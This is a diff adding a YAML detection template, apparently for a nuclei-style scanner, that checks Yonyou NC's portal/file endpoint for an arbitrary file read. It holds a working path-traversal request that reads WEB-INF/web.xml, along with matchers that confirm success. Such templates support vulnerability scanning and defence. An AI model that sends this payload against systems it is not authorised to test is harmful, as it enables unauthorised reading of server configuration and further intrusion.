@@ -1,0 +1,26 @@
+id: yonyou-nc-portalfile-fileread
+info:
+    name: 用友NC portal/file 任意文件读取漏洞
+    author: xlens
+    severity: high
+    reference:
+        - https://mp.weixin.qq.com/s/dA1R1uWYLl3YD9hGxPts2w
+    tags: xlens-seed,yonyou-nc-portalfile-fileread,yonyou,nc,fileread
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/portal/file?cmd=getFileLocal&fileid=..%2F..%2F..%2F..%2Fwebapps/nc_web/WEB-INF/web.xml'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - <web-app
+        - type: word
+          part: body
+          words:
+            - nc.bs.framework.server.WebApplicationStartupHook
